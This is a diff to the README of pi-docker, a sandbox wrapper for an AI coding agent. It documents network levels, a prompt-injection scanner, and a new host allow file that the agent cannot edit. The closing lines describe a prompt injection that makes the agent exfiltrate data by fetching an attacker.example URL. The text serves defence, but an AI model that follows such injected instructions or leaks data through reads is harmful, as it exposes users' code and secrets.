@@ -187,7 +187,9 @@ pi-docker --shell                          # bash in the container, for debuggin
 | `--level N` | Network level, see [Network](#network). `2` (default): the web is read-only. `3` adds pi-guard. `1`: model provider only. `0`: open network. |
 | `--trust HOST` | Level 3: do not scan the pages of `HOST` with pi-guard. Repeatable. |
 | `--open-network` | Same as `--level 0`. |
-| `--allow HOST` | Let pi send data to `HOST`, not only read it. Repeatable. |
+| `--allow HOST` | Let pi send data to `HOST`, not only read it, for this session. Repeatable. |
+| `--save` | With `--allow`: also write the hosts to the allow file. |
+| `--list` | Show the hosts pi may send data to and where they come from, then exit. |
 | `--login` | Publish the OAuth callback ports for this run. This run uses an open network. See [Authentication](#authentication). |
 | `--shell` | Start `bash` in the container instead of pi. |
 | `--mount-ro PATH` | Also mount `PATH` read-only, at the same path. Repeatable. |
@@ -216,6 +218,7 @@ The wrapper reads these environment variables:
 | `PI_DOCKER_GUARD_THRESHOLD` | `0.92` | Score from which pi-guard flags a page. |
 | `PI_DOCKER_PROVIDERS` | `anthropic` | Model providers to allow, separated by spaces. Names from [`proxy/providers.txt`](proxy/providers.txt). |
 | `PI_DOCKER_ALLOW` | none | Hosts pi may send data to, separated by spaces. |
+| `PI_DOCKER_CONFIG_DIR` | `~/.config/pi-docker` | Folder of the allow file, `allow.txt`. |
 | `PI_DOCKER_TRUST` | none | Hosts pi-guard skips at level 3, separated by spaces. |
 | `PI_DOCKER_HOME` | `~/.pi-docker` | Host directory mounted as `~/.pi` in the container. |
 | `PI_DOCKER_ENGINE` | auto | `docker` or `podman`. Docker is preferred when both exist. |
@@ -345,16 +348,29 @@ say, and pi tells you:
 ```text
 pi-docker blocked this request: POST api.example.com/v1/items would send data,
 and the web is read-only for hosts that are not allowed.
-Tell the user: to let pi send data to api.example.com, exit pi and run
-`pi-docker --allow api.example.com -c` in the project folder (-c continues this
-session).
+Tell the user: to let pi send data to api.example.com, add the line
+`api.example.com` to ~/.config/pi-docker/allow.txt, which applies at once, or
+exit pi and run `pi-docker --allow api.example.com -c` in the project folder
+(-c continues this session, --save keeps the host).
 ```
 
-`-c` continues the last session, so you lose nothing. Wrapper options such as
-`--allow` go before pi's own arguments like `-c`. Allow hosts
-for good with `PI_DOCKER_ALLOW="api.example.com"` in your shell profile.
-There is no list inside the container that pi could edit: the list is a
-start option of the wrapper on your host.
+There are two ways to allow a host:
+
+- **The allow file.** Add one host per line to `~/.config/pi-docker/allow.txt`.
+  At levels 2 and 3 the change applies to every running session at once, with
+  no restart, and it applies to a typo you fix just the same: correct or
+  delete the line. At level 1 the file is read when a session starts.
+- **The option.** `pi-docker --allow api.example.com -c` allows the host for
+  this session only; add `--save` to write it to the file as well. Wrapper
+  options such as `--allow` go before pi's own arguments like `-c`, which
+  continues the last session.
+
+`pi-docker --list` shows what is allowed and where each host comes from. When
+a session ends, pi-docker names the `--allow` hosts that pi never contacted,
+which is how a typo shows up.
+
+The file lives on your machine and the proxy only gets it read-only, so pi
+cannot add a host to it. Only you can.
 
 **What this does not stop:** a read can still carry data. A prompt injection
 can make pi fetch `https://attacker.example/?q=<some code>`, and the attacker
